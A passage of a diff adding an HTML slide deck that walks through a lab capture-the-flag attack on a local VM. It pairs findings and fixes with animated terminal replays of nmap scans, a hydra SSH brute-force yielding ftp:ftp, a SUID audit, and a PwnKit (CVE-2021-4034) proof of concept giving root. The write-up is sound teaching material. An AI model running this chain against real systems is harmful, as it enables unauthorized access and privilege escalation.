+            <p><strong>Anonymous FTP access.</strong> <span class="gloss" tabindex="0">ProFTPD<span class="gloss-tip" role="tooltip">FTP (File Transfer Protocol) is an old protocol for uploading/downloading files, running on port 21 by default. ProFTPD is one specific program that implements it — a piece of software a sysadmin installs to run an FTP server (other implementations exist too, like vsftpd). <code>nmap -sV</code> fingerprinted this server's banner and identified it as ProFTPD specifically. The anonymous-login issue below is a configuration choice, not a bug in ProFTPD itself — different from <code>mod_copy</code> (CVE-2015-3306), an actual vulnerable ProFTPD module that was checked for separately and ruled out.</span></span> allowed anonymous logins,
+              exposing FTP root (which overlapped the web root) to anyone. <strong>Fix:</strong>
+              disable anonymous login in <code>proftpd.conf</code> unless the server is meant to
+              be a public drop with no sensitive/reused content.</p>
+          </div>
+          <div class="roadmap-item">
+            <span class="num">2</span><span class="status done">found</span>
+            <p><strong>Weak, reused SSH credentials (<code>ftp:ftp</code>).</strong> A service
+              account had interactive SSH login with a trivial, username-matching password,
+              found with a small, targeted <span class="gloss" tabindex="0">hydra<span class="gloss-tip" role="tooltip">hydra is a network login brute-forcer — point it at a service (here, <code>ssh://</code>) with a username list and a password list, and it tries every combination against the live service until one is accepted or the lists run out. The tool itself does nothing clever; the actual skill is choosing a small, informed list instead of a generic mass wordlist.</span></span>
+              run. <strong>Fix:</strong> enforce a real password policy or key-only auth
+              (<code>PasswordAuthentication no</code>); service accounts should get
+              <code>/usr/sbin/nologin</code>, not a shell.</p>
+          </div>
+          <div class="roadmap-item">
+            <span class="num">3</span><span class="status done">found</span>
+            <p><strong>Unpatched <span class="gloss" tabindex="0"><code>pkexec</code><span class="gloss-tip" role="tooltip"><code>pkexec</code> is a real, legitimate system tool (part of polkit) that lets an authorized user run a command as another user — similar in purpose to <code>sudo</code>, but using the polkit authentication framework, often with a GUI prompt on desktop systems. Like <code>sudo</code>, it needs root's power to grant that, so it's installed as a SUID-root binary. CVE-2021-4034 (PwnKit) is a bug in this specific program that lets an unprivileged user trick it into running arbitrary code as root instead of the intended command.</span></span> — CVE-2021-4034.</strong> polkit 0.105
+              without the ESM backport, vulnerable to PwnKit. <strong>Fix:</strong> patch polkit
+              to a fixed version, and periodically audit the SUID set
+              (<code>find / -perm -4000</code>) for anything outdated or unnecessary.</p>
+          </div>
+        </div>
+        <p style="color:var(--muted); font-size:.9rem;">One weak entry point was enough to reach
+          local enumeration — defense in depth (patching + credential hygiene + least privilege)
+          is what actually closes this, not any single control.</p>
+      </div>
+    </section>
+
+    <!-- SLIDE 8 — RETROSPECTIVE -->
+    <section class="slide" id="slide-7">
+      <div class="slide-inner">
+        <span class="eyebrow">Retrospective</span>
+        <h2 class="slide-title">What held up, what's thin</h2>
+        <div class="two-col">
+          <div class="card">
+            <p style="font-weight:600; color:var(--accent-2);">Went well</p>
+            <ul class="list-plain" style="margin-top:.6rem;">
+              <li>SHA1 verified before import — ruled out a corrupted/tampered asset up front.</li>
+              <li>Solved the "no IP" constraint properly: bridged networking + MAC-matched
+                <code>nmap -sn</code>, not a NAT shortcut.</li>
+              <li><code>SITE HELP</code> checked before assuming <code>mod_copy</code> applied —
+                one command, no wasted exploitation attempt.</li>
+              <li>Brute-forced deliberately — a small list built from what was already known
+                (the <code>ftp</code> account), not a generic mass wordlist.</li>
+              <li><code>pkexec</code> version and missing ESM backport confirmed before running
+                the PoC, not fired speculatively.</li>
+            </ul>
+          </div>
+          <div class="card">
+            <p style="font-weight:600; color:var(--accent);">Could be better</p>
+            <ul class="list-plain" style="margin-top:.6rem;">
+              <li>No documented fallback path if PwnKit had already been patched (cron jobs,
+                capabilities, writable service files).</li>
+              <li>No timing data per phase — hard to see where time was actually lost
+                (e.g. the <code>mod_copy</code> dead end) vs. where it was efficient.</li>
+              <li><code>hydra</code> list reasoning ("small and targeted") isn't documented in
+                detail — worth capturing for repeatability.</li>
+              <li>Web enumeration wasn't pushed further (extra wordlists, vhosts, param fuzzing)
+                — didn't matter here, but wasn't consciously ruled out either.</li>
+              <li>Only one successful run recorded — no re-verification from a clean snapshot.</li>
+            </ul>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- SLIDE 9 — RECAP -->
+    <section class="slide" id="slide-8" style="align-items:flex-start;">
+      <div class="slide-inner">
+        <span class="eyebrow">Recap</span>
+        <h2 class="slide-title">The whole chain, in one diagram</h2>
+        <p style="font-size:.94rem; color:var(--ink-soft);">Same nine steps as the animated
+          terminal earlier, laid out as a static flow — recon branches that dead-ended are shown
+          alongside the branch that actually led to root.</p>
+        <div class="mermaid-wrap">
+          <pre class="mermaid">
+flowchart TD
+    A["nmap -sn ping sweep&lt;br/&gt;+ MAC match"] --> B["nmap -sV -p-&lt;br/&gt;21 FTP · 22 SSH · 80 HTTP"]
+    B --> C["Anonymous FTP allowed"]
+    C --> D{"SITE HELP:&lt;br/&gt;mod_copy present?"}
+    D -- "No — ruled out" --> E["FTP root = web root&lt;br/&gt;(recon only, dead end)"]
+    B --> F["gobuster web brute-force"]
+    F --> G["No extra attack surface"]
+    B --> H["SSH allows password auth"]
+    H --> I["targeted hydra brute-force"]
+    I --> J["valid creds: ftp:ftp"]
+    J --> K["SSH foothold as ftp"]
+    K --> L{"sudo -l rules for ftp?"}
+    L -- "None — ruled out" --> M["SUID audit:&lt;br/&gt;find / -perm -4000"]
+    M --> N["unpatched pkexec 0.105 found"]
+    N --> O["CVE-2021-4034 (PwnKit) PoC"]
+    O --> P["root shell obtained"]
+    P --> Q["cat /root/root.txt"]
+    Q --> R["🚩 flag captured"]
+          </pre>
+        </div>
+      </div>
+    </section>
+
+    <!-- SLIDE 10 — CLOSE -->
+    <section class="slide" id="slide-9">
+      <div class="slide-inner" style="align-items:flex-start;">
+        <span class="eyebrow">Flag captured</span>
+        <h2 class="slide-title" style="margin-bottom:.2rem;">/root/root.txt</h2>
+        <p style="font-size:.92rem; color:var(--muted);">Blurred on purpose — you'll be popping
+          this same VM soon. Click the screenshot if you want to see it anyway.</p>
+        <button type="button" class="flag-reveal" id="flagReveal" aria-pressed="false">
+          <img class="flag-frame" id="flagImg" src="flag.png" alt="Screenshot of cat /root/root.txt run as root, showing the captured flag. Blurred by default — click to reveal." style="max-height:44vh;" />
+          <span class="flag-reveal-label mono" id="flagRevealLabel">click to reveal ↻</span>
+        </button>
+        <dl class="kv">
+          <dt>repo</dt><dd>local</dd>
+          <dt>path</dt><dd><code>ftp</code> (SSH, weak creds) → <code>root</code> (CVE-2021-4034)</dd>
+          <dt>captured</dt><dd>2026-07-23 17:37 BST — before any write-up commit</dd>
+        </dl>
+      </div>
+    </section>
+
+  </div>
+
+  <nav class="deck-nav">
+    <button class="navbtn" id="prevBtn">[ ← ]</button>
+    <div class="navcenter">
+      <div class="dots" id="dots"></div>
+      <span class="slidecount mono" id="slideCount">01 / 10</span>
+    </div>
+    <button class="navbtn" id="nextBtn">[ → ]</button>
+  </nav>
+</div>
+
+<div class="hint mono" id="hint">use ← → or space to navigate</div>
+
+<script>
+(() => {
+  const slidesEl = document.getElementById('slides');
+  const slides = Array.from(document.querySelectorAll('.slide'));
+  const total = slides.length;
+  const dotsEl = document.getElementById('dots');
+  const slideCount = document.getElementById('slideCount');
+  const prevBtn = document.getElementById('prevBtn');
+  const nextBtn = document.getElementById('nextBtn');
+  const hint = document.getElementById('hint');
+  const reduceMotion = window.matchMedia('(prefers-reduced-motion: reduce)').matches;
+
+  let index = 0;
+
+  for (let i = 0; i < total; i++) {
+    const dot = document.createElement('button');
+    dot.className = 'dot' + (i === 0 ? ' active' : '');
+    dot.setAttribute('aria-label', 'Go to slide ' + (i + 1));
+    dot.addEventListener('click', () => goTo(i));
+    dotsEl.appendChild(dot);
+  }
+  const dots = Array.from(dotsEl.children);
+
+  function pad(n) { return String(n).padStart(2, '0'); }
+
+  function render() {
+    slidesEl.style.transform = `translateX(-${index * 100}%)`;
+    dots.forEach((d, i) => d.classList.toggle('active', i === index));
+    slideCount.textContent = `${pad(index + 1)} / ${pad(total)}`;
+    prevBtn.disabled = index === 0;
+    nextBtn.disabled = index === total - 1;
+    if (index === 3 && !demoPlayed) playDemo();
+    if (index === 0 && !heroPlayed) playHero();
+  }
+
+  function goTo(i) {
+    index = Math.max(0, Math.min(total - 1, i));
+    render();
+  }
+
+  prevBtn.addEventListener('click', () => goTo(index - 1));
+  nextBtn.addEventListener('click', () => goTo(index + 1));
+
+  window.addEventListener('keydown', (e) => {
+    if (e.key === 'ArrowRight' || e.key === ' ') { e.preventDefault(); goTo(index + 1); }
+    if (e.key === 'ArrowLeft') { e.preventDefault(); goTo(index - 1); }
+  });
+
+  let hintTimer = setTimeout(() => hint.classList.add('show'), 1200);
+  window.addEventListener('keydown', () => { hint.classList.remove('show'); clearTimeout(hintTimer); }, { once: true });
+  slidesEl.addEventListener('click', () => hint.classList.remove('show'));
+
+  /* ---------- typewriter engine ---------- */
+  function typeInto(container, events, onDone) {
+    container.innerHTML = '';
+    const cursor = document.createElement('span');
+    cursor.className = 'cursor';
+
+    if (reduceMotion) {
+      events.forEach(ev => {
+        if (ev.type === 'line' || ev.type === 'type') {
+          const span = document.createElement('span');
+          if (ev.cls) span.className = ev.cls;
+          span.textContent = ev.text + (ev.type === 'line' ? '\n' : '');
+          container.appendChild(span);
+        }
+      });
+      container.appendChild(cursor);
+      if (onDone) onDone();
+      return { cancel() {} };
+    }
+
+    let cancelled = false;
+    let lineSpan = null;
+
+    async function run() {
+      for (const ev of events) {
+        if (cancelled) return;
+        if (ev.type === 'wait') {
+          await sleep(ev.ms);
+          continue;
+        }
+        if (ev.type === 'type') {
+          lineSpan = document.createElement('span');
+          if (ev.cls) lineSpan.className = ev.cls;
+          container.insertBefore(lineSpan, cursor);
+          for (const ch of ev.text) {
+            if (cancelled) return;
+            lineSpan.textContent += ch;
+            await sleep(ev.speed || 14);
+          }
+          container.insertBefore(document.createTextNode('\n'), cursor);
+          continue;
+        }
+        if (ev.type === 'line') {
+          const span = document.createElement('span');
+          if (ev.cls) span.className = ev.cls;
+          span.textContent = ev.text;
+          container.insertBefore(span, cursor);
+          container.insertBefore(document.createTextNode('\n'), cursor);
+          continue;
+        }
+      }
+      if (onDone) onDone();
+    }
+    container.appendChild(cursor);
+    run();
+    container.scrollTop = container.scrollHeight;
+    return { cancel() { cancelled = true; } };
+  }
+
+  function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
+
+  /* ---------- hero terminal ---------- */
+  let heroPlayed = false;
+  const heroTerm = document.getElementById('heroTerm');
+  function playHero() {
+    heroPlayed = true;
+    typeInto(heroTerm, [
+      { type: 'type', text: '$ nmap -sn 10.106.3.0/24', cls: 'prompt', speed: 14 },
+      { type: 'line', text: 'Host 10.106.3.28 is up (MAC B2:30:ED:D9:C7:D5)', cls: 'info' },
+      { type: 'wait', ms: 250 },
+      { type: 'type', text: '$ ssh ftp@10.106.3.28', cls: 'prompt', speed: 14 },
+      { type: 'line', text: 'password: ftp' },
+      { type: 'line', text: '$ ' },
+    ]);
+  }
+
+  /* ---------- attack chain demo terminal ---------- */
+  let demoPlayed = false;
+  const demoTerm = document.getElementById('demoTerm');
+  const demoLabel = document.getElementById('demoLabel');
+  const demoVerdict = document.getElementById('demoVerdict');
+  const replayDemo = document.getElementById('replayDemo');
+  let activeRun = null;
+
+  function playDemo() {
+    demoPlayed = true;
+    if (activeRun) activeRun.cancel();
+    demoTerm.classList.remove('term-flatline');
+    demoLabel.textContent = 'host — attacking 10.106.3.28';
+    demoVerdict.className = 'verdict alive';
+    demoVerdict.textContent = 'uid=0(root) gid=0(root) — root shell obtained via CVE-2021-4034.';
+
+    activeRun = typeInto(demoTerm, [
+      { type: 'type', text: '$ nmap -sV -p- 10.106.3.28', cls: 'prompt', speed: 12 },
+      { type: 'line', text: '21/tcp open ftp   ProFTPD', cls: 'dim' },
+      { type: 'line', text: '22/tcp open ssh   OpenSSH 7.2p2', cls: 'dim' },
+      { type: 'line', text: '80/tcp open http  Apache 2.4.18', cls: 'dim' },
+      { type: 'wait', ms: 250 },
+      { type: 'type', text: '$ nmap --script ftp-anon -p 21 10.106.3.28', cls: 'prompt', speed: 12 },
+      { type: 'line', text: 'Anonymous FTP login allowed (230)', cls: 'dim' },
+      { type: 'wait', ms: 200 },
+      { type: 'type', text: '$ curl -v -Q "SITE HELP" ftp://10.106.3.28/', cls: 'prompt', speed: 12 },
+      { type: 'line', text: 'mod_copy not present — dead end ruled out', cls: 'dim' },
+      { type: 'wait', ms: 250 },
+      { type: 'type', text: '$ hydra -L users.txt -P passwords.txt ssh://10.106.3.28', cls: 'prompt', speed: 12 },
+      { type: 'line', text: '[22][ssh] login: ftp   password: ftp', cls: 'alive' },
+      { type: 'wait', ms: 250 },
+      { type: 'type', text: '$ ssh ftp@10.106.3.28', cls: 'prompt', speed: 12 },
+      { type: 'line', text: 'password: ftp' },
+      { type: 'wait', ms: 150 },
+      { type: 'type', text: 'ftp@ubuntu:~$ sudo -l', cls: 'prompt', speed: 12 },
+      { type: 'line', text: '(sudo not permitted for ftp)', cls: 'dim' },
+      { type: 'wait', ms: 150 },
+      { type: 'type', text: 'ftp@ubuntu:~$ find / -perm -4000 -type f 2>/dev/null', cls: 'prompt', speed: 12 },
+      { type: 'line', text: '/usr/bin/pkexec', cls: 'info' },
+      { type: 'wait', ms: 150 },
+      { type: 'type', text: 'ftp@ubuntu:~$ pkexec --version', cls: 'prompt', speed: 12 },
+      { type: 'line', text: 'pkexec version 0.105  (no +esm1 backport)', cls: 'dim' },
+      { type: 'wait', ms: 250 },
+      { type: 'type', text: 'ftp@ubuntu:/tmp$ gcc poc.c -o poc && ./poc', cls: 'prompt', speed: 12 },
+      { type: 'wait', ms: 300 },
+      { type: 'type', text: '# id', cls: 'prompt', speed: 12 },
+      { type: 'line', text: 'uid=0(root) gid=0(root) groups=0(root),1001(ftp)', cls: 'alive' },
+    ]);
+  }
+
+  replayDemo.addEventListener('click', () => playDemo());
+
+  /* ---------- flip cards ---------- */
+  function makeFlippable(card) {
+    if (!card) return;
+    const toggleFlip = () => {
+      const flipped = card.classList.toggle('flipped');
+      card.setAttribute('aria-pressed', String(flipped));
+    };
+    card.addEventListener('click', toggleFlip);
+    card.addEventListener('keydown', (e) => {
+      if (e.key === 'Enter' || e.key === ' ') {
+        e.preventDefault();
+        e.stopPropagation();
+        toggleFlip();
+      }
+    });
+  }
+  makeFlippable(document.getElementById('modCopyCard'));
+  makeFlippable(document.getElementById('auditShCard'));
+
+  /* ---------- flag reveal ---------- */
+  const flagReveal = document.getElementById('flagReveal');
+  if (flagReveal) {
+    flagReveal.addEventListener('click', () => {
+      const revealed = flagReveal.getAttribute('aria-pressed') === 'true';
+      flagReveal.setAttribute('aria-pressed', String(!revealed));
+    });
+  }
+
+  render();
+})();
+</script>
+<script type="module">
+  import mermaid from 'https://cdn.jsdelivr.net/npm/mermaid@11/dist/mermaid.esm.min.mjs';
+  mermaid.initialize({
+    startOnLoad: false,
+    theme: 'base',
+    themeVariables: {
+      background: '#060f0b',
+      primaryColor: '#0e1a16',
+      primaryTextColor: '#cfe9dc',
+      primaryBorderColor: '#22e0a5',
+      lineColor: '#4d6a5e',
+      secondaryColor: '#14231d',
+      secondaryTextColor: '#cfe9dc',
+      tertiaryColor: '#0e1a16',
+      fontFamily: 'ui-monospace, "SF Mono", "JetBrains Mono", Menlo, monospace',
+      fontSize: '13px'
+    }
+  });
+  mermaid.run({ querySelector: '.mermaid' });
+</script>
+</body>
+</html>
